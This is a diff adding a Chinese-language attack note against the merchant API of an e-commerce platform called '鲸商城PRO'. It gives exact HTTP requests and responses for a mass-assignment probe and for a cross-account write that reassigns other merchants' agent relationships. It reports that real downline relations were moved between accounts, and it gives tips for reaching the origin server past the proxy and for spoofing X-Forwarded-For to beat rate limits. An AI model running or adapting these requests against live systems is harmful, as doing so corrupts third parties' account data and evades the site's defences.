@@ -1,0 +1,62 @@
+# 鲸商城PRO /merchantApi 认证态写动作：mass-assignment + 跨账号关系写入
+
+前置：任一有效商户 Merchant-Token；直连源站（--noproxy '*' / --resolve），间隔 ≥1.5s。
+
+## 1) user/updateUsername — 字段白名单缺失（仅 username 生效）
+
+POST /merchantApi/user/updateUsername HTTP/1.1
+Host: <HOST>
+Merchant-Token: <REDACTED_TOKEN>
+Content-Type: application/json
+
+{"username":"zzprobe999","id":99999,"role":"admin","money":99999}
+
+→ 200 {"code":1,"msg":"修改成功","data":null}
+
+回读（必须做）：
+POST /merchantApi/user/userinfo HTTP/1.1
+Merchant-Token: <REDACTED_TOKEN>
+
+{}
+→ 200 {"code":1,"data":{"id":84,"username":"zzprobe999","token":"<REDACTED>","safe_mode":0}}
+
+敏感字段矩阵（money / freeze_money / role / is_admin / parent_id / level / group_id / safe_mode / token）
+投入后回读零变化 → 只落了同类 username 字段，不构成提权。
+回滚：{"username":"<原名>"} 再回读核对复原。
+
+## 2) MyAgent/addAgentUser — 跨账号关系写入
+
+POST /merchantApi/MyAgent/addAgentUser HTTP/1.1
+Host: <HOST>
+Merchant-Token: <REDACTED_TOKEN>
+Content-Type: application/json
+
+{"username":"<他人 merchant username>","user_id":1091}
+
+→ 200 {"code":1,"msg":"success","data":null}
+
+落库证据：
+POST /merchantApi/MyAgent/userList HTTP/1.1
+Merchant-Token: <REDACTED_TOKEN>
+
+{"current":1,"pageSize":100}
+→ 200 {"code":1,"data":{"total":4,"list":[
+  {"id":32303,"agent_id":1091,"create_time":1794562627,
+   "agent":{"id":1091,"nickname":"小伊","link":"shop/5ROHOW6Q"}}, ...]}}
+
+create_time 即投递时刻，证明关系行真落库。
+
+阴性对照：单投 {"user_id":1091}（不带 username）→「没有搜索到用户」。
+
+## 3) 影响面与边界
+
+- 关系被搬移：原账号下家 119 → 4，目标账号 7 → 147（真实代理体系被污染）。
+- 未解锁读：以 1091 调 agentGoodsList / Order / Goods 均 total=0，自作用域未解除。
+- 结论：数据完整性破坏 + 后续权限面放大风险；不是直接读他人数据。
+
+## 4) 失败原因
+
+- 401：头名写错（Merchant-Token，非 Bearer）；跨域 token 不通用。
+- 「没有搜索到用户」：username 大小写/空格不符。
+- 403 / CF 页：走了代理，加 --noproxy '*' 或 --resolve。
+- 「操作频繁」：XFF 未逐发随机（kb 600）。
